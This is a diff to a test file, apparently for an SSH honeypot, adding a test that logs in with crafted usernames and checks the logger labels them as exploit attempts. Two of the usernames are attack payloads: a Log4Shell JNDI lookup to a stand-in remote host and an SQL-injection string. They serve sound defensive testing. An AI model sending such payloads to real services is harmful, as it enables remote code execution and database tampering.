@@ -1,4 +1,5 @@
 import asyncio
+import contextlib
 
 import asyncssh
 import pytest
@@ -59,3 +60,27 @@ async def test_login_and_command_are_logged(ssh_port, database):
         assert "logout" in await asyncio.wait_for(process.stdout.read(), TIMEOUT)
 
     await assert_session_logged(database, "ssh", ssh_port)
+
+
+@pytest.mark.parametrize("username, expected", [
+    ("${jndi:ldap://198.51.100.7/a}", "exploit_attempt"),
+    ("admin'--", "exploit_attempt"),
+    ("selection", "pubkey_guess"),
+])
+async def test_public_key_username_is_classified(ssh_port, database, username, expected):
+    with contextlib.suppress(asyncssh.PermissionDenied):
+        async with asyncssh.connect(
+            LOOPBACK,
+            ssh_port,
+            username=username,
+            client_keys=[asyncssh.generate_private_key("ssh-ed25519")],
+            preferred_auth="publickey",
+            known_hosts=None,
+            agent_path=None,
+            config=None,
+        ):
+            pass
+
+    rows = [row for row in await database.query_recent_logs() if row["event_type"] == "auth_attempt_pubkey"]
+    assert rows
+    assert {row["classification"] for row in rows} == {expected}
